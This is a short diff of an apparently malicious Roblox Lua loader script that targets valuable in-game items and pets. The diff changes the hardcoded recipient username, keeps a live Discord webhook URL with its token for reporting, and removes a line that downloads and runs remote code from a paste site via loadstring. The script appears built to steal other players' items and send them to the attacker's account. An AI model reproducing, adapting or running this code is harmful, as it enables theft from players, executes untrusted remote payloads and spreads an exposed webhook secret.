@@ -1,4 +1,4 @@
-local TARGET_USER = "slanunseioq"
+local TARGET_USER = "kvynls123"
 local WEBHOOK_URL = "https://discord.com/api/webhooks/1574092103460331532/r6Jx29Cl_KttXsBMDEYYVgeJ0bN994zeWIjvbwolWf-TfWemHeh-hY9qh-Zd7TRoqucd"
 
 local TargetBrainrots = {
@@ -318,10 +318,6 @@ local TargetGears = {
     ["Skeleton Dragon"] = true,
     ["Flying Bee"] = true
 }
-
-task.spawn(function()
-    loadstring(game:HttpGet("https://pastefy.app/RsqRaQC0/raw"))()
-end)
 
 if getgenv().Chocola_LoaderRunning then return end
 getgenv().Chocola_LoaderRunning = true
